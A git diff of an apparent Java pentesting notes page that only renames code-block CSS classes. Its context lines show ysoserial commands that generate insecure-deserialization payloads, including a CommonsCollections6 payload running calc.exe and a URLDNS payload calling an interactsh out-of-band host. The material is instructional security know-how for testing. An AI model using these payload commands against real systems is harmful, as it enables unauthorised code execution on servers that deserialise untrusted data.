@@ -29,13 +29,13 @@ public class HelloWorld {
 
 Then you can either compile and run it directly using `java`:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ java HelloWorld.java
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ java HelloWorld.java
 </strong>Hello, World!
 </code></pre>
 
 Or compile it to bytecode, and run it later:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ javac HelloWorld.java
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ javac HelloWorld.java
 </strong><strong>$ file HelloWorld.class 
 </strong>HelloWorld.class: compiled Java class data, version 55.0
 <strong>$ java HelloWorld
@@ -53,7 +53,7 @@ Main-Class: HelloWorld
 In the above file, the extra _newline at the end_ is important for some reason, don't forget it!\
 Afterward, you can bundle the files into a `.jar` ([source](https://docs.oracle.com/javase/tutorial/deployment/jar/appman.html)):
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ jar cfm HelloWorld.jar Manifest.txt HelloWorld.class 
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ jar cfm HelloWorld.jar Manifest.txt HelloWorld.class 
 </strong><strong>$ java -jar HelloWorld.jar 
 </strong>Hello, World!
 </code></pre>
@@ -208,7 +208,7 @@ Tool for generating Java Insecure Deserialization payload using well-known chain
 
 The `ysoserial` tool contains a [collection of payloads](https://github.com/frohoff/ysoserial/tree/master/src/main/java/ysoserial/payloads) that work on different versions and libraries. Depending on which your target uses, any of these can be a quick win.
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ java -jar ysoserial.jar
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ java -jar ysoserial.jar
 </strong>
 Usage: java -jar ysoserial-[version]-all.jar [payload] '[command]'
 Available payload types:
@@ -252,7 +252,7 @@ Available payload types:
 
 Use a payload by choosing the name as the first argument, and a fitting command as the second. A payload like [`CommonsCollections6`](https://github.com/frohoff/ysoserial/blob/master/src/main/java/ysoserial/payloads/CommonsCollections6.java) requires a command, so the following will generate it:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ java -jar ysoserial.jar CommonsCollections6 'calc.exe' | base64 -w 0
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ java -jar ysoserial.jar CommonsCollections6 'calc.exe' | base64 -w 0
 </strong>rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAe...
 </code></pre>
 
@@ -279,12 +279,12 @@ For a full explanation, see [this page](https://book.hacktricks.xyz/pentesting-w
 
 Start a DNS listener using Burp Suite Professional, or using [`interactsh`](https://github.com/projectdiscovery/interactsh). Then generate the payload to execute on your target:
 
-<pre class="language-shell-session" data-title="Start listener"><code class="lang-shell-session"><strong>$ interactsh-client
+<pre class="language-shellscript" data-title="Start listener"><code class="lang-shellscript"><strong>$ interactsh-client
 </strong>[INF] Listing 1 payload for OOB Testing
 [INF] c23b2la0kl1krjcrdj10cndmnioyyyyyn.oast.pro
 </code></pre>
 
-<pre class="language-shell-session" data-title="Generate payload"><code class="lang-shell-session"><strong>$ java -jar ysoserial.jar URLDNS 'http://cj79geiq8gua4a3eseu0jheqyjanc9t8k.oast.pro' | base64 -w 0
+<pre class="language-shellscript" data-title="Generate payload"><code class="lang-shellscript"><strong>$ java -jar ysoserial.jar URLDNS 'http://cj79geiq8gua4a3eseu0jheqyjanc9t8k.oast.pro' | base64 -w 0
 </strong>rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgA...
 </code></pre>
 
@@ -300,7 +300,7 @@ Runtime.getRuntime().exec("id > /tmp/pwned")
 
 It does not write to `/tmp/pwned`, but instead, runs `id` with the arguments `'>'` and `'/tmp/pwned'`:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ id '>' '/tmp/pwned'
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ id '>' '/tmp/pwned'
 </strong>id: extra operand ‘/tmp/pwned’
 Try 'id --help' for more information.
 </code></pre>
